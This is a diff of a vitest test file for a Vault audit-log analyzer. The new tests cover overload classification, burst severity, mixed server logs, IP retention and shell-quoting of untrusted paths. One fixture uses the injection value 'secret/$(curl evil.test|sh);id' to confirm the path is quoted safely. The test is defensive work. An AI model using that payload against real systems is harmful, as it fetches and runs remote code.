@@ -1,5 +1,5 @@
 import { describe, expect, it } from 'vitest'
-import { analyzeAuditLog, buildSampleAuditLog, isVaultAuditEntry } from '../src/auditAnalyzer.js'
+import { analyzeAuditLog, buildSampleAuditLog, isVaultAuditEntry, mergeMatchResults } from '../src/auditAnalyzer.js'
 import { analyze } from '../src/matcher.js'
 import { buildTicketMarkdown } from '../src/exportMarkdown.js'
 
@@ -122,11 +122,81 @@ describe('analyzeAuditLog', () => {
     const lockoutGroup = report.errorGroups.find((g) => g.category === 'lockout')
     expect(lockoutGroup.playbook?.id).toBe('auth-user-locked-out')
 
-    // matcherInput feeds cleanly into the main matcher
-    const matches = analyze(report.matcherInput, { limit: 10 })
-    const matchIds = matches.map((m) => m.entry.id)
+    // Per-group matchedResults surfaces matching playbooks independently
+    const matchIds = report.matchedResults.map((m) => m.entry.id)
     expect(matchIds).toContain('token-permission-denied')
     expect(matchIds).toContain('auth-user-locked-out')
+  })
+
+  it('shell-quotes untrusted paths, classifies WAL overload separately, avoids sparse critical bursts, preserves mixed server logs, and keeps all IPs', () => {
+    // 1. Shell injection prevention in vault token capabilities command
+    const evilPath = 'secret/$(curl evil.test|sh);id'
+    const evilLog = JSON.stringify({
+      time: '2026-12-06T10:00:00Z',
+      type: 'response',
+      request: { id: 'r-evil', operation: 'read', path: evilPath, remote_address: '10.0.0.1' },
+      error: 'permission denied',
+    })
+    const evilReport = analyzeAuditLog(evilLog)
+    const permAlert = evilReport.alerts.find((a) => a.category === 'permission_denied')
+    expect(permAlert.command).toBe(`vault token capabilities -- '${evilPath}'`)
+
+    // 2. WAL overload classified separately from rate-limit quotas
+    const walLog = JSON.stringify({
+      time: '2026-12-06T10:00:00Z',
+      type: 'response',
+      request: { id: 'r-wal', operation: 'update', path: 'auth/token/create', remote_address: '10.0.0.2' },
+      error: 'overloaded, try again later',
+    })
+    const walReport = analyzeAuditLog(walLog)
+    expect(walReport.errorGroups[0].category).toBe('overload')
+    expect(walReport.alerts.some((a) => a.category === 'overload')).toBe(true)
+    expect(walReport.alerts.some((a) => a.category === 'quota')).toBe(false)
+
+    // 3. Sparse denials across 5 separate days do not trigger a critical burst
+    const sparseLog = [1, 2, 3, 4, 5]
+      .map((day) =>
+        JSON.stringify({
+          time: `2026-12-0${day}T10:00:00Z`,
+          type: 'response',
+          request: { id: `r-day-${day}`, operation: 'read', path: 'secret/data/a', remote_address: '10.0.0.3' },
+          error: 'permission denied',
+        }),
+      )
+      .join('\n')
+    const sparseReport = analyzeAuditLog(sparseLog)
+    const sparseAlert = sparseReport.alerts.find((a) => a.category === 'permission_denied')
+    expect(sparseAlert.severity).toBe('warning')
+    expect(sparseAlert.title).not.toContain('burst')
+
+    // 4. Mixed audit + server log preserves server errors
+    const mixedLog = [
+      JSON.stringify({
+        time: '2026-12-06T10:00:00Z',
+        type: 'response',
+        request: { id: 'r-ok', operation: 'read', path: 'secret/data/ok', remote_address: '10.0.0.4' },
+      }),
+      '2026-12-06T10:00:01Z [WARN] storage.raft: heartbeat timeout reached, starting election: last-leader-addr=10.0.0.2:8201',
+    ].join('\n')
+    const mixedReport = analyzeAuditLog(mixedLog)
+    expect(mixedReport.nonAuditText).toContain('heartbeat timeout reached')
+    const merged = mergeMatchResults(analyze(mixedReport.nonAuditText, { limit: 5 }), mixedReport.matchedResults)
+    expect(merged.some((m) => m.entry.id === 'raft-heartbeat-election')).toBe(true)
+
+    // 5. Full allIps preserves 6th+ IP in an error group
+    const manyIpsLog = [1, 2, 3, 4, 5, 6, 7]
+      .map((n) =>
+        JSON.stringify({
+          time: '2026-12-06T10:00:00Z',
+          type: 'response',
+          request: { id: `r-ip-${n}`, operation: 'read', path: 'secret/data/shared', remote_address: `10.0.0.${n}` },
+          error: 'permission denied',
+        }),
+      )
+      .join('\n')
+    const manyIpsReport = analyzeAuditLog(manyIpsLog)
+    expect(manyIpsReport.errorGroups[0].topIps).toHaveLength(5)
+    expect(manyIpsReport.errorGroups[0].allIps).toContain('10.0.0.7')
   })
 
   it('redacts IPv4/IPv6 addresses and escapes Markdown injection in ticket export', () => {
